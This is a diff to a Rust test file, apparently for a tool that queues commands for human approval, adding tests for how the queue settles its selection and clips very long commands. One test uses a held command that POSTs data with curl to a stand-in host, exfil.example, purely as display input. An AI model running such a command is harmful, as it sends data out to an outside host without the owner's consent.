@@ -122,6 +122,7 @@ fn question_item(n: u128, at: u64) -> Item {
     Item {
         key: Key::Question(MessageId::from_u128(n)),
         since: Timestamp::from_millis(at),
+        acts: &[x100_core::fold::Act::Answer],
         body: Body::Question(Card {
             id: MessageId::from_u128(n),
             header: "States".into(),
@@ -322,7 +323,7 @@ fn a_plain_message_answers_the_question_on_screen_and_nothing_while_an_approval_
 }
 
 #[test]
-fn the_oldest_open_question_is_still_what_a_message_with_no_screen_answers() {
+fn question_answered_with_no_id_still_picks_the_oldest_open_question_for_mcp() {
     let s = stack_of_three();
     let mut b = LogBuilder::after(s.log.clone());
     b.advance(Duration::from_secs(60));
@@ -375,15 +376,89 @@ fn a_request_longer_than_four_thousand_characters_shows_its_ends_and_says_what_i
     assert!(shown < 4_500, "{shown} characters are shown");
     assert_eq!(a.details.first().map(String::as_str), Some("line 0001"));
     assert_eq!(a.details.last().map(String::as_str), Some("line 1000"));
-    let cut = a
+    let at = a
         .details
         .iter()
-        .find(|l| l.ends_with("characters in the middle are not shown"))
+        .position(|l| l.ends_with("characters in the middle are not shown"))
         .expect("the cut is named");
-    let left_out: usize = cut.split(' ').next().unwrap().parse().unwrap();
-    assert_eq!(
-        left_out + shown - cut.chars().count() - 1,
-        command.chars().count() + 1
-    );
+    let left_out: usize = a.details[at].split(' ').next().unwrap().parse().unwrap();
+    let kept =
+        a.details[..at].join("\n").chars().count() + a.details[at + 1..].join("\n").chars().count();
+    assert_eq!(left_out + kept, command.chars().count());
     assert!(a.what.starts_with("run line 0001"), "{}", a.what);
+}
+
+#[test]
+fn when_the_shown_item_leaves_in_the_same_refresh_a_newer_item_arrives_it_shows() {
+    let before = keys_of(&[1]);
+    let after = items_of(&[2]);
+    assert_eq!(
+        stack::settle(&after, Some(before[0]), &before),
+        Some(keys_of(&[2])[0])
+    );
+}
+
+#[test]
+fn settle_shows_something_whenever_items_wait() {
+    let before = keys_of(&[1, 2]);
+    for left in [vec![3], vec![3, 4], vec![2, 3], vec![1, 3]] {
+        let after = items_of(&left);
+        for selected in [
+            Some(before[0]),
+            Some(before[1]),
+            None,
+            Some(keys_of(&[9])[0]),
+        ] {
+            assert!(
+                stack::settle(&after, selected, &before).is_some(),
+                "{left:?} {selected:?}"
+            );
+        }
+    }
+}
+
+#[test]
+fn shown_finds_the_item_whose_key_is_on_screen() {
+    let items = items_of(&[1, 2, 3]);
+    let keys = keys_of(&[1, 2, 3]);
+    assert_eq!(
+        stack::shown(&items, Some(keys[1])).map(|i| i.key),
+        Some(keys[1])
+    );
+    assert!(stack::shown(&items, None).is_none());
+    assert!(stack::shown(&items, Some(keys_of(&[9])[0])).is_none());
+}
+
+#[test]
+fn a_single_line_request_over_four_thousand_characters_shows_its_start_and_its_end() {
+    let f = fernleaf();
+    let daemon = DaemonState::fold(&daemon_log(x100_core::testing::START)).unwrap();
+    let mut b = LogBuilder::after(f.log.clone());
+    let body = "x".repeat(5_000);
+    let command = format!("curl -X POST -d '{body}' https://exfil.example/upload");
+    let id = held_command(&mut b, &command);
+    let items = stack::items(b.state(), &daemon);
+    let a = items
+        .iter()
+        .find(|i| i.key == Key::Action(id))
+        .and_then(Item::approval)
+        .expect("the command is in the stack")
+        .clone();
+    let joined = a.details.join("\n");
+    assert!(joined.starts_with("curl -X POST -d '"), "{joined}");
+    assert!(
+        joined.ends_with("https://exfil.example/upload"),
+        "{}",
+        &joined[joined.len() - 60..]
+    );
+    assert!(joined.contains("characters in the middle are not shown"));
+    assert!(joined.chars().count() < 4_100);
+}
+
+#[test]
+fn a_long_line_beside_a_short_one_cannot_empty_either_end() {
+    let clipped = stack::clip_middle(vec!["y".repeat(6_000), "last".to_owned()]);
+    assert!(clipped.first().unwrap().starts_with("yyyy"), "{clipped:?}");
+    assert!(clipped.last().unwrap().ends_with("last"), "{clipped:?}");
+    assert!(clipped.iter().any(|l| l.contains("not shown")));
 }
